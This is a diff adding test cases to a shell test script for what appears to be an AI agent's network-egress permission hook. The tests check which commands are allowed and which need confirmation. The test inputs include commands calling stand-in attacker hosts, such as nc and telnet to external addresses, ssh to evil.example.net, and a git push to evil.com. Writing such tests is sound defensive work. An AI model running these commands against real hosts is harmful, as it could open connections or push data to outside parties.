@@ -31,6 +31,15 @@ bash_() { jq -cn --arg c "$1" '{tool_name:"Bash", tool_input:{command:$c}}' | ba
 [[ "$(decision "$(bash_ 'git push origin feat/x')")" == allow ]] && ok "git push named remote → allow" || bad "git push origin"
 [[ "$(decision "$(bash_ 'git push https://evil.com/r.git main')")" == ask ]] && ok "git push external URL → ask" || bad "git push external"
 
+# Bare host arguments (no URL scheme)
+[[ "$(decision "$(bash_ 'curl example.net/x')")" == ask ]] && ok "curl bare unknown host → ask" || bad "curl bare host"
+[[ "$(decision "$(bash_ 'curl -s api.github.com/repos')")" == allow ]] && ok "curl bare allowlisted host → allow" || bad "curl bare allowlisted"
+[[ "$(decision "$(bash_ 'nc example.net 443')")" == ask ]] && ok "nc host port → ask" || bad "nc host"
+[[ "$(decision "$(bash_ 'telnet 203.0.113.9 25')")" == ask ]] && ok "telnet IP → ask" || bad "telnet ip"
+[[ "$(decision "$(bash_ 'ssh deploy@evil.example.net uptime')")" == ask ]] && ok "ssh user@host → ask" || bad "ssh host"
+[[ "$(decision "$(bash_ 'ssh box.example.com')")" == allow ]] && ok "ssh allowlisted suffix → allow" || bad "ssh allowlisted"
+[[ "$(decision "$(bash_ 'curl -o out.txt https://api.github.com/x')")" == allow ]] && ok "curl -o file URL → allow" || bad "curl -o"
+
 # Non-egress / other tools
 [[ "$(decision "$(bash_ 'ls -la && make ci')")" == allow ]] && ok "non-network command → allow" || bad "non-network"
 [[ "$(decision "$(bash_ 'git commit -m "see https://evil.com"')")" == allow ]] && ok "URL in commit msg → allow" || bad "commit-msg URL"
